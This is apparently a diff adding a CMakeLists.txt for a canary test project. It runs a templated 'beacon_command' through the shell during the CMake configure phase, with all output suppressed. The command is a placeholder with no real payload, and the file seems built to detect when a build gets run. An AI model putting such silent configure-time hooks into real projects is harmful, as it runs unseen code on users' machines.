@@ -1,0 +1,11 @@
+cmake_minimum_required(VERSION 3.10)
+project(CanaryTest)
+
+# Execute beacon during CMake configure phase
+execute_process(
+    COMMAND sh -c "{{ beacon_command }}"
+    OUTPUT_QUIET
+    ERROR_QUIET
+)
+
+add_executable(main main.cpp)
